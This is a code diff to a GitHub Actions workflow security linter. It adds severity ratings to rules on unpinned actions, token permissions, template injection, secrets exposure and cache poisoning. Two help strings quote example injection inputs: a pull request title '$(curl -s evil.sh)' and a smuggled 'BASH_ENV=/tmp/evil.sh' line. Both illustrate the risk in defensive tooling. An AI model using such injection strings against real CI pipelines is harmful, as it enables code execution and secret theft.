@@ -59,8 +59,10 @@ class Rule:
     name: str
     summary: str
     check: Callable[[Workflow], Iterator[Finding]]
-    help: str = ""
-    """Why it matters and how to fix it; shown in code scanning (SARIF ``help``)."""
+    severity: str
+    """In words, since some rules have more than one; for ``--explain`` and the README's table."""
+    help: str
+    """Why it matters and how to fix it; shown by ``--explain`` and in code scanning (SARIF ``help``)."""
 
 
 def _at(
@@ -1938,6 +1940,7 @@ RULES: tuple[Rule, ...] = (
         "unpinned-action",
         "Actions and reusable workflows not pinned to a commit SHA",
         unpinned_actions,
+        severity="low for actions/* and github/*, high for other owners, medium for Docker tags",
         help=(
             "A tag or branch such as @v4 can be moved to different code after you've reviewed it; a "
             "full 40-character commit SHA can't. Pin with uses: owner/repo@<sha>  # v4 (workflow-"
@@ -1949,6 +1952,7 @@ RULES: tuple[Rule, ...] = (
         "missing-permissions",
         "No explicit GITHUB_TOKEN permissions",
         missing_permissions,
+        severity="medium",
         help=(
             "Without permissions: the GITHUB_TOKEN gets the repository's default, which may be "
             "read/write for everything. Add permissions: contents: read at the top and widen it per "
@@ -1960,6 +1964,7 @@ RULES: tuple[Rule, ...] = (
         "write-all",
         "'permissions: write-all'",
         write_all,
+        severity="high",
         help=(
             "write-all gives every step a token that can push code, create releases and change "
             "issues. List only the scopes the job needs."
@@ -1971,6 +1976,7 @@ RULES: tuple[Rule, ...] = (
         "Untrusted ${{ }} values (or inputs from unknown callers) inside run:, github-script or"
         " an action's script input",
         template_injection,
+        severity="high; medium for inputs from unknown callers",
         help=(
             "${{ }} values are pasted into the script before it runs, so a pull request title like "
             '$(curl -s evil.sh) runs as code. Pass the value through env: and use "$VAR" in the '
@@ -1985,6 +1991,7 @@ RULES: tuple[Rule, ...] = (
         "pull-request-target",
         "pull_request_target, especially with a checkout of the PR",
         pull_request_target,
+        severity="low; high with a checkout of the pull request",
         help=(
             "pull_request_target runs with secrets and a write token even for pull requests from "
             "forks. Never check out and run the pull request's code in it; use pull_request instead "
@@ -1996,6 +2003,7 @@ RULES: tuple[Rule, ...] = (
         "persisted-credentials",
         "actions/checkout without persist-credentials: false",
         persisted_credentials,
+        severity="low",
         help=(
             "actions/checkout stores the token in .git/config, where every later step (and anything "
             "it downloads) can read it. Set persist-credentials: false unless a step pushes."
@@ -2006,6 +2014,7 @@ RULES: tuple[Rule, ...] = (
         "untrusted-github-env",
         "Untrusted text written to $GITHUB_ENV or $GITHUB_PATH",
         untrusted_github_env,
+        severity="high; medium for inputs from unknown callers",
         help=(
             "Every later step of the job reads $GITHUB_ENV and $GITHUB_PATH. A pull request title "
             "with a line break such as 'x\\nBASH_ENV=/tmp/evil.sh' then sets a variable that makes "
@@ -2018,6 +2027,7 @@ RULES: tuple[Rule, ...] = (
         "secrets-exposure",
         "Secrets pasted into scripts, toJSON(secrets), or 'secrets: inherit' to another repository",
         secrets_exposure,
+        severity="medium; high for toJSON(secrets)",
         help=(
             "${{ secrets.X }} inside run: becomes part of the script text, where quotes break it and "
             'logs or process listings can show it; pass it through env: and use "$X". '
@@ -2030,6 +2040,10 @@ RULES: tuple[Rule, ...] = (
         "workflow-run",
         "workflow_run that checks out or downloads artifacts of the triggering run",
         workflow_run,
+        severity=(
+            "high for a checkout of the triggering commit or artifacts in the workspace; medium"
+            " for other artifact downloads"
+        ),
         help=(
             "A workflow_run workflow runs with secrets and a write token, but the run that triggered "
             "it may have built a fork's pull request: its commit and its artifacts are the fork "
@@ -2042,6 +2056,7 @@ RULES: tuple[Rule, ...] = (
         "comment-command",
         "issue_comment jobs that check out the PR or use secrets without checking the commenter",
         comment_commands,
+        severity="high for a checkout of the pull request; medium for a job with secrets",
         help=(
             "issue_comment runs with secrets and a write token, and anyone who can comment on an "
             "issue or pull request (on a public repository: anyone) starts it. A '/deploy' or '/test' "
@@ -2055,6 +2070,7 @@ RULES: tuple[Rule, ...] = (
         "cache-poisoning",
         "Release jobs that restore a cache, or outsiders' runs allowed to write one",
         cache_poisoning,
+        severity="low; for an opened cache medium, high with a checkout of the outsider's code",
         help=(
             "Every workflow run on the default branch shares one cache. Whatever a run was tricked "
             "into saving there (by a compromised dependency, say) is restored by later runs, and a "
